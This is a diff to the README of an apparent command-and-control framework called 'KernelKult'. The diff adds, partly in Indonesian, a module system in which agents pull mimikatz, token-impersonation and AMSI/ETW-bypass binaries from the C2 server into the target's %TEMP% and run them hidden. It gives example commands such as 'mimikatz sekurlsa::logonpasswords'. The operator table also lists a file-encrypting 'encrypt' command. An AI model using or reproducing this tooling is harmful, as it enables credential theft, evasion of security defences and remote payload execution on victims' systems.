@@ -76,6 +76,31 @@ In C2 Mode:
 
 ---
 
+---
+
+## Modular Toolkit
+
+KernelKult mendukung eksekusi alat pihak ketiga secara on-demand melalui sistem modular.
+
+### 1. Persiapan Modul
+Letakkan binary Windows (.exe) yang ingin digunakan ke dalam direktori `c2/modules/` pada server C2.
+- `c2/modules/mimikatz.exe`
+- `c2/modules/token.exe`
+- `c2/modules/bypass.exe`
+
+### 2. Cara Penggunaan
+Setelah masuk ke dalam sesi agent (`use agent <id>`), gunakan perintah berikut:
+
+| Perintah | Deskripsi | Contoh |
+|----------|-----------|--------|
+| `mimikatz <cmd>` | Eksekusi Mimikatz ritual | `mimikatz sekurlsa::logonpasswords` |
+| `token <list\|impersonate>` | Token manipulation | `token list` |
+| `bypass <amsi\|etw\|all>` | Evasion patching | `bypass amsi` |
+
+Agent akan otomatis mengunduh modul dari C2 jika belum ada di direktori `%TEMP%` target, mengeksekusinya tanpa jendela, dan mengembalikan output secara real-time.
+
+---
+
 ## Operator CLI Commands
 
 | Command | Description |
@@ -88,6 +113,9 @@ In C2 Mode:
 | `upload <source> <dest>` | Upload file to agent (staged automatically) |
 | `encrypt <path>` | Securely lock file with unique AES key |
 | `pivot check` | Parallelized subnet discovery (50 threads) |
+| `mimikatz <args>` | Execute Mimikatz on target |
+| `token <args>` | Execute Token module |
+| `bypass <args>` | Execute Bypass module |
 | `back` | Return to previous menu |
 
 ---
